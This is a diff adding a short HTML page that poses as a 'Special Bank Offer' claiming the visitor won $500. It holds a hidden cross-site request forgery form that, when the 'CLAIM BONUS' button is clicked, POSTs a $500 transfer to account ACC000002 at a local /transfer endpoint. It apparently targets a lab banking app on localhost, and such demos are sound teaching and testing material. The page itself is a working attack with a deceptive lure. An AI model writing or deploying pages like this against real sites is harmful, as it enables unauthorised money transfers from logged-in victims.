@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Special Bank Offer</title>
+</head>
+<body>
+
+<h1> You won $500! Click to claim </h1>
+
+<!-- Hidden CSRF attack -->
+<form id="csrfAttackForm" action="http://127.0.0.1:8000/transfer" method="POST">
+    <input type="hidden" name="to_account" value="ACC000002">
+    <input type="hidden" name="amount" value="500">
+</form>
+
+<button onclick="document.getElementById('csrfAttackForm').submit();">
+    CLAIM BONUS
+</button>
+
+</body>
+</html>
